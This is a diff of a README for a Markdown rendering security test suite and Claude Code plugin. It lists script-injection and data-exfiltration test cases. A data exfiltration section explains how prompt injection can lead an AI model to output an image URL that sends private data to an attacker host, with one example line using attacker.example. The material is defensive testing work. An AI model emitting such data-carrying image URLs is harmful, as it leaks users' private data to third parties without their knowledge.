@@ -1,78 +1,69 @@
 # Markdown Test Cases
 
-Markdown cases to paste into any app that renders Markdown (chat, comments, notes, AI chat interfaces), each with the result a correct and safe renderer should give.
+35 Markdown test cases for any app that renders Markdown (chat, comments, notes, AI chat interfaces). Each case says what a correct, safe renderer should do with it.
 
-**Page:** https://stavares843.github.io/markdown-testing/markdown-testing.html
+There are two ways to use them:
 
-## What's covered
-
-**Syntax**
-- Headers
-- Emphasis
-- Unordered list
-- Ordered list
-- Links
-- Images
-- Blockquotes
-- Inline code
-- Fenced code block
-- Table of contents with anchors
-- Abbreviations
-- Escaping characters
-- Raw HTML: superscript
-- Strikethrough in tables
-- Task list
-
-**Script injection**
-- javascript: link
-- javascript: link, obfuscated
-- javascript: in a reference link
-- javascript: autolink
-- javascript: in an image
-- data: HTML URL
-- Attribute breakout in an image URL
-- Raw HTML: script and event handlers
-- Raw HTML: links and frames
-- file: URLs
-- KaTeX \href
-
-**Data exfiltration**
-- Image with data in the URL
-- Reference-style image with data
-- Raw HTML image with data
-- Image from an unknown domain
-- Link text that hides the real URL
-
-**Should stay as text**
-- Shell command in a code block
-- Python in a code block
-- javascript: inside inline code
-- Script text inside math
-
-## Data exfiltration
-
-When an app renders Markdown written by an AI model, prompt injection can make the model write an image whose URL carries private data, such as `![](https://attacker.example/p.png?d=SECRET)`. The browser loads the image and sends the data, with no click and no script. HTML sanitizers like DOMPurify allow these images by default because they aren't XSS. Blocking them needs an image domain allowlist, an image proxy, or a Content-Security-Policy `img-src` rule.
+- **The page.** Copy a case, paste it into your app and compare the result: https://stavares843.github.io/markdown-testing/markdown-testing.html
+- **The Claude Code plugin.** Claude runs every case through your project's real Markdown pipeline and reports what fails, with the fix.
 
 ## Claude Code plugin
 
-This repo is also a Claude Code plugin. It runs the same cases through your project's real Markdown pipeline (renderer, plugins and sanitizer), checks the HTML, and reports what fails with the fix for your setup.
+### Install
 
 ```
 /plugin marketplace add stavares843/markdown-testing
 /plugin install markdown-security-test@markdown-testing
 ```
 
-Then ask Claude whether your Markdown rendering is safe, or run `/md-test`.
+### Use
 
-The cases live in `skills/markdown-security-test/cases.json`, which the page loads too.
+Run `/md-test`, or ask something like "is our Markdown rendering safe?". To test one part of the app, pass it: `/md-test src/chat`.
 
-## How to use the page
+### What it does
+
+1. Finds every place the project turns Markdown into HTML: the renderer (marked, markdown-it, react-markdown, remark, python-markdown, goldmark and others), its options and plugins, the sanitizer, and where the HTML ends up. It also reads the Content-Security-Policy.
+2. Writes a temporary script that runs all 35 cases through that exact pipeline. It doesn't install packages or change application code without asking.
+3. Parses the HTML and checks it: `javascript:`, `vbscript:` and `data:` URLs after decoding, `on*` attributes, dangerous elements, images loaded from unknown domains, and code that should have stayed as text.
+4. Reports a pass, fail, warn or not-supported result per case, quotes the HTML that failed, and lists the fixes for your setup.
+5. Deletes the temporary script, or keeps it as a regression test if you want.
+
+## What's covered
+
+| Group | Cases | Passes when | Cases |
+|---|---|---|---|
+| Syntax | 15 | renders correctly | Headers, Emphasis, Unordered list, Ordered list, Links, Images, Blockquotes, Inline code, Fenced code block, Table of contents with anchors, Abbreviations, Escaping characters, Raw HTML: superscript, Strikethrough in tables, Task list |
+| Script injection | 11 | no script can run | javascript: link, javascript: link, obfuscated, javascript: in a reference link, javascript: autolink, javascript: in an image, data: HTML URL, Attribute breakout in an image URL, Raw HTML: script and event handlers, Raw HTML: links and frames, file: URLs, KaTeX \href |
+| Data exfiltration | 5 | no request to an unknown domain | Image with data in the URL, Reference-style image with data, Raw HTML image with data, Image from an unknown domain, Link text that hides the real URL |
+| Should stay as text | 4 | shown as code or text | Shell command in a code block, Python in a code block, javascript: inside inline code, Script text inside math |
+
+## Data exfiltration
+
+When an app renders Markdown written by an AI model, prompt injection can make the model write an image whose URL carries private data, such as `![](https://attacker.example/p.png?d=SECRET)`. The browser loads the image and sends the data, with no click and no script.
+
+HTML sanitizers like DOMPurify allow these images by default, because they aren't XSS. To block them you need an image domain allowlist, an image proxy, or a Content-Security-Policy `img-src` rule.
+
+## Using the page
 
 1. Open the page.
-2. Copy a case (or use Copy all) and paste it into your app.
+2. Copy a case, or use Copy all, and paste it into your app.
 3. Compare what renders with the Expected line under the case.
 
-Every payload is shown as plain text on the page and runs nothing. Exfiltration cases use `attacker.example`, a reserved domain.
+You can search the cases and filter them by group. Every payload is shown as plain text on the page and runs nothing. Exfiltration cases use `attacker.example`, a reserved domain.
+
+## Repo layout
+
+```
+markdown-testing.html                       the page
+skills/markdown-security-test/cases.json    the cases, used by the page and the plugin
+skills/markdown-security-test/SKILL.md      what the plugin does
+commands/md-test.md                         the /md-test command
+.claude-plugin/                             plugin and marketplace manifests
+```
+
+## Adding a case
+
+Add an object to `cases.json` with `group` (`syntax`, `xss`, `exfil` or `inert`), `title`, `code` and `expect`. The page and the plugin both pick it up.
 
 ## License
 
